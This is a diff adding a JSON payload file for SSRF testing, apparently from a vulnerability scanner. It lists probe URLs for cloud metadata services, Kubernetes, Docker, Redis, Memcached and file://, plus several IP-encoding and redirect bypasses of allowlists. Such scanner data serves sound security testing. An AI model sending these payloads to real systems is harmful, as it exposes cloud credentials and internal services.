@@ -1,0 +1,346 @@
+{
+  "schema_version": 2,
+  "category": "ssrf",
+  "name": "Server-Side Request Forgery",
+  "payloads": [
+    {
+      "id": "ssrf_oob_http",
+      "payload": "http://CANARY/ssrf",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "oob",
+        "baseline"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "OOB HTTP callback (definitive proof)",
+      "description": "A hit on the canary host proves the server fetched the URL, whatever the response body says."
+    },
+    {
+      "id": "ssrf_oob_dns",
+      "payload": "http://CANARY.sentinel-dns.invalid/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "oob",
+        "dns"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "OOB DNS-only callback (egress HTTP filtered)"
+    },
+    {
+      "id": "ssrf_aws_metadata",
+      "payload": "http://169.254.169.254/latest/meta-data/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "critical",
+      "tags": [
+        "cloud",
+        "aws",
+        "metadata"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "ami-id|instance-id|security-groups|iam/"
+      },
+      "name": "AWS IMDSv1 metadata"
+    },
+    {
+      "id": "ssrf_aws_metadata_v2_token",
+      "payload": "http://169.254.169.254/latest/api/token",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "cloud",
+        "aws",
+        "metadata",
+        "imdsv2"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "^[A-Za-z0-9+/=_-]{40,}$"
+      },
+      "name": "AWS IMDSv2 token endpoint",
+      "description": "A bare token body means IMDSv2 is reachable, and IMDSv1 may still be blocked."
+    },
+    {
+      "id": "ssrf_gcp_metadata",
+      "payload": "http://metadata.google.internal/computeMetadata/v1/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "critical",
+      "tags": [
+        "cloud",
+        "gcp",
+        "metadata"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "computeMetadata|instance/|project/"
+      },
+      "name": "GCP metadata server",
+      "description": "Requires the Metadata-Flavor: Google header; the scanner adds it on cloud probes."
+    },
+    {
+      "id": "ssrf_azure_metadata",
+      "payload": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+      "contexts": [
+        "url"
+      ],
+      "severity": "critical",
+      "tags": [
+        "cloud",
+        "azure",
+        "metadata"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\"compute\"|\"vmId\"|\"location\""
+      },
+      "name": "Azure instance metadata",
+      "description": "Requires Metadata: true header."
+    },
+    {
+      "id": "ssrf_digitalocean_metadata",
+      "payload": "http://169.254.169.254/metadata/v1.json",
+      "contexts": [
+        "url"
+      ],
+      "severity": "critical",
+      "tags": [
+        "cloud",
+        "digitalocean",
+        "metadata"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\"droplet_id\"|\"hostname\""
+      },
+      "name": "DigitalOcean metadata"
+    },
+    {
+      "id": "ssrf_kubernetes_api",
+      "payload": "https://kubernetes.default.svc/api/v1/namespaces",
+      "contexts": [
+        "url"
+      ],
+      "severity": "critical",
+      "tags": [
+        "cloud",
+        "kubernetes"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\"kind\":\"NamespaceList\"|\"items\""
+      },
+      "name": "In-cluster Kubernetes API"
+    },
+    {
+      "id": "ssrf_docker_socket_tcp",
+      "payload": "http://127.0.0.1:2375/version",
+      "contexts": [
+        "url"
+      ],
+      "severity": "critical",
+      "tags": [
+        "container",
+        "docker"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\"ApiVersion\"|\"Version\""
+      },
+      "name": "Unauthenticated Docker daemon"
+    },
+    {
+      "id": "ssrf_localhost_file",
+      "payload": "file:///etc/passwd",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "file-scheme"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "root:[^:]*:0:0:"
+      },
+      "name": "file:// scheme accepted"
+    },
+    {
+      "id": "ssrf_gopher_redis",
+      "payload": "gopher://127.0.0.1:6379/_INFO",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "gopher",
+        "redis"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "redis_version|connected_clients"
+      },
+      "name": "gopher:// → Redis INFO"
+    },
+    {
+      "id": "ssrf_dict_memcached",
+      "payload": "dict://127.0.0.1:11211/stats",
+      "contexts": [
+        "url"
+      ],
+      "severity": "medium",
+      "tags": [
+        "dict",
+        "memcached"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "STAT pid|STAT curr_items"
+      },
+      "name": "dict:// → Memcached stats"
+    },
+    {
+      "id": "ssrf_internal_port_scan",
+      "payload": "http://127.0.0.1:PORT/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "medium",
+      "tags": [
+        "port-scan",
+        "internal"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Internal port probe",
+      "description": "Replace PORT; response time/body differences reveal open internal services."
+    },
+    {
+      "id": "ssrf_decimal_ip",
+      "payload": "http://2130706433/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "bypass",
+        "ip-encoding"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Decimal IP for 127.0.0.1 (blocklist bypass)",
+      "bypass_techniques": [
+        "ip_encoding"
+      ]
+    },
+    {
+      "id": "ssrf_octal_ip",
+      "payload": "http://0177.0.0.1/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "bypass",
+        "ip-encoding"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Octal IP (blocklist bypass)",
+      "bypass_techniques": [
+        "ip_encoding"
+      ]
+    },
+    {
+      "id": "ssrf_ipv6_mapped",
+      "payload": "http://[::ffff:127.0.0.1]/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "high",
+      "tags": [
+        "bypass",
+        "ipv6"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "IPv4-mapped IPv6 address",
+      "bypass_techniques": [
+        "ipv6_mapping"
+      ]
+    },
+    {
+      "id": "ssrf_dns_rebind_hint",
+      "payload": "http://127.0.0.1.nip.io/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "medium",
+      "tags": [
+        "bypass",
+        "dns"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Wildcard-DNS host resolving to loopback",
+      "bypass_techniques": [
+        "dns_name"
+      ]
+    },
+    {
+      "id": "ssrf_redirect_chain",
+      "payload": "http://CANARY/redirect?to=http://127.0.0.1:80/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "medium",
+      "tags": [
+        "bypass",
+        "redirect"
+      ],
+      "oracle": {
+        "type": "oob"
+      },
+      "name": "Validator-bypass via redirect",
+      "description": "The URL passes allowlist checks, the redirect target does not."
+    },
+    {
+      "id": "ssrf_legacy_aws_meta",
+      "payload": "http://169.254.169.254/latest/meta-data/",
+      "contexts": [
+        "url"
+      ],
+      "severity": "critical",
+      "tags": [
+        "cloud",
+        "aws",
+        "legacy"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "ami-id|instance-id|security-groups"
+      },
+      "name": "Legacy AWS metadata probe"
+    }
+  ]
+}
